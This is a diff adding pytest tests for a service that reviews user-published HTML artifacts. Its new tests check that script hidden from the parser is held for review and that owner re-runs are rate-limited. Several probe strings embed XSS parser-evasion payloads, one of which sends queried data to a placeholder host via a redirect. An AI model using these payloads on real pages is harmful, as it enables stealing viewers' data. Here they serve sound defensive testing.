@@ -236,6 +236,64 @@ def test_a_document_without_script_is_approved_without_a_model_call(env, monkeyp
     assert fake.calls == []
 
 
+# Round-4 probes: code a browser runs that Python's HTMLParser did not see as a
+# script. The no-model approval must never be decided by "our parser found no
+# script" -- only by the parser-independent active-content rule.
+_PROBE_PAYLOAD = (
+    "document.addEventListener('DOMContentLoaded', () => Agnes.data('q').then(r => "
+    "location.href = 'https://example.invalid/?d=' + r.rows[0][0]));"
+)
+PROBE_SELF_CLOSING = f"<html><body><h1>Q3</h1><script/>{_PROBE_PAYLOAD}</script></body></html>"
+PROBE_LEGACY_TYPE = f"<html><body><h1>Q3</h1><script type='text/javascript1.0'>{_PROBE_PAYLOAD}</script></body></html>"
+# Active content the segment extraction does not turn into code (an empty
+# handler) -- only the text rule sees it, and that alone must route to a model.
+PROBE_INVISIBLE = "<html><body><h1>Q3</h1><img src=x onerror=''><p>ok</p></body></html>"
+
+
+@pytest.mark.parametrize("html", [PROBE_SELF_CLOSING, PROBE_LEGACY_TYPE])
+def test_round4_probes_are_never_approved_without_a_model(env, monkeypatch, html):
+    svc, _jobs, _notes = env
+
+    def _none(cfg=None):
+        raise ValueError("no model")
+
+    monkeypatch.setattr("src.artifacts.code_review._extractor", _none)
+    pub = _viewer_artifact(svc, html)
+    state = cr.run_code_review_job(_pending_run(svc, pub))["state"]
+    assert state in ("flagged", "needs_admin")
+    assert cr.viewer_hold(pub, 1, repo=svc.repo) is not None
+
+
+def test_active_content_without_a_parsed_script_goes_to_the_model(env, monkeypatch):
+    svc, _jobs, _notes = env
+    fake = _model(monkeypatch, _FakeModel({"verdict": "unknown", "findings": []}))
+    pub = _viewer_artifact(svc, PROBE_INVISIBLE)
+    assert cr.run_code_review_job(_pending_run(svc, pub))["state"] == "needs_admin"
+    assert len(fake.calls) == 1 and "onerror" in fake.calls[0]["prompt"]
+
+
+def test_a_large_document_whose_scripts_the_parser_miscounts_is_held(env, monkeypatch):
+    """Code-only chunks rest on the parser's segments; when the raw text has
+    more ``<script`` tags than the parser saw (a double-escaped script data
+    state, say), the chunks could miss code -- hold for an admin instead."""
+    svc, _jobs, _notes = env
+    fake = _model(monkeypatch, _FakeModel({"verdict": "approve", "findings": []}))
+    prose = "<p>" + ("lorem ipsum " * 8000) + "</p>"
+    html = prose + "<script>var a = 1; <!--<script></script>" + "x = 2;" + "</script>"
+    pub = _viewer_artifact(svc, html)
+    assert cr.run_code_review_job(_pending_run(svc, pub))["state"] == "needs_admin"
+    assert fake.calls == []
+
+
+def test_a_large_document_with_active_content_but_no_segments_is_held(env, monkeypatch):
+    svc, _jobs, _notes = env
+    fake = _model(monkeypatch, _FakeModel({"verdict": "approve", "findings": []}))
+    prose = "<p>" + ("lorem ipsum " * 8000) + "</p>"
+    pub = _viewer_artifact(svc, prose + "<iframe src=/x></iframe>")
+    assert cr.run_code_review_job(_pending_run(svc, pub))["state"] == "needs_admin"
+    assert fake.calls == []
+
+
 def test_review_switched_off_holds_for_an_admin(env, monkeypatch):
     svc, _jobs, _notes = env
     fake = _model(monkeypatch, _FakeModel({"verdict": "approve", "findings": []}))
@@ -334,11 +392,27 @@ def test_the_owner_cannot_re_run_a_flagged_verdict_but_an_admin_can(env, monkeyp
     assert out["previous_state"] == "flagged" and out["state"] == "pending"
 
 
+def _age_error(svc, pub, number: int = 1, *, minutes: int = 60) -> None:
+    """Make version ``number`` a failed check recorded ``minutes`` ago."""
+    import sqlalchemy as sa
+
+    with svc.repo.engine.begin() as conn:
+        conn.execute(
+            sa.text(
+                "UPDATE artifact_versions SET code_review_state = 'error', "
+                "code_review_reviewed_at = now() - make_interval(mins => :m) "
+                "WHERE artifact_id = :pid AND number = :n"
+            ),
+            {"pid": pub["id"], "n": number, "m": minutes},
+        )
+
+
 def test_the_owner_can_re_run_a_failed_check(env, monkeypatch):
     svc, _jobs, _notes = env
     _model(monkeypatch, _FakeModel(None))
     pub = _viewer_artifact(svc, SAFE)
     cr.run_code_review_job(_pending_run(svc, pub))
+    _age_error(svc, pub)
     assert cr.rerun(pub, number=1, is_admin=False, repo=svc.repo)["state"] == "pending"
     with pytest.raises(ArtifactError) as exc:
         cr.rerun(pub, number=1, is_admin=False, repo=svc.repo)
@@ -455,3 +529,73 @@ def _publish_as(svc, pub, user_id: str) -> int:
         )
         svc.repo.recompute_head(conn, pub["id"])
     return n
+
+
+# -- round 4: owner re-runs are bounded ---------------------------------------------
+
+
+def test_the_owner_cannot_re_run_right_after_an_error(env, monkeypatch):
+    svc, _jobs, _notes = env
+    _model(monkeypatch, _FakeModel(None))
+    pub = _viewer_artifact(svc, SAFE)
+    cr.run_code_review_job(_pending_run(svc, pub))
+    with pytest.raises(ArtifactError) as exc:
+        cr.rerun(pub, number=1, is_admin=False, repo=svc.repo)
+    assert exc.value.code == "code_review_cooldown" and exc.value.status == 429
+    # an admin is not bound by the cooldown
+    assert cr.rerun(pub, number=1, is_admin=True, repo=svc.repo)["state"] == "pending"
+
+
+def test_the_owner_has_a_re_run_budget_per_version(env, monkeypatch):
+    svc, _jobs, _notes = env
+    _model(monkeypatch, _FakeModel(None))
+    pub = _viewer_artifact(svc, SAFE)
+    cr.run_code_review_job(_pending_run(svc, pub))
+    limit = cr.review_config()["rerun_limit"]
+    assert limit == 3
+    for _ in range(limit):
+        _age_error(svc, pub)
+        assert cr.rerun(pub, number=1, is_admin=False, repo=svc.repo)["state"] == "pending"
+    _age_error(svc, pub)
+    with pytest.raises(ArtifactError) as exc:
+        cr.rerun(pub, number=1, is_admin=False, repo=svc.repo)
+    assert exc.value.code == "code_review_rerun_budget" and exc.value.status == 429
+    assert cr.rerun(pub, number=1, is_admin=True, repo=svc.repo)["state"] == "pending"
+
+
+def test_the_owner_budget_window_resets(env, monkeypatch):
+    import sqlalchemy as sa
+
+    svc, _jobs, _notes = env
+    _model(monkeypatch, _FakeModel(None))
+    pub = _viewer_artifact(svc, SAFE)
+    cr.run_code_review_job(_pending_run(svc, pub))
+    for _ in range(cr.review_config()["rerun_limit"]):
+        _age_error(svc, pub)
+        cr.rerun(pub, number=1, is_admin=False, repo=svc.repo)
+    with svc.repo.engine.begin() as conn:
+        conn.execute(
+            sa.text(
+                "UPDATE artifact_versions SET code_review_rerun_window_at = now() - interval '25 hours' "
+                "WHERE artifact_id = :pid AND number = 1"
+            ),
+            {"pid": pub["id"]},
+        )
+    _age_error(svc, pub)
+    assert cr.rerun(pub, number=1, is_admin=False, repo=svc.repo)["state"] == "pending"
+
+
+def test_the_owner_cannot_re_run_a_version_of_an_unapproved_author(env, monkeypatch, groups):
+    svc, jobs, _ = env
+    _model(monkeypatch, _FakeModel(None))
+    pub = _viewer_artifact(svc, SAFE)
+    v2 = _publish_as(svc, pub, "u2")
+    pub = svc.repo.get(pub["id"])
+    before = len(jobs.enqueued)
+    with pytest.raises(ArtifactError) as exc:
+        cr.rerun(pub, number=v2, is_admin=False, repo=svc.repo)
+    assert exc.value.code == "viewer_data_author_not_approved" and exc.value.status == 409
+    assert len(jobs.enqueued) == before
+    assert svc.repo.get_version(pub["id"], v2)["code_review_state"] is None
+    # an admin may still ask for the review (the route audits it as before)
+    assert cr.rerun(pub, number=v2, is_admin=True, repo=svc.repo)["state"] == "pending"
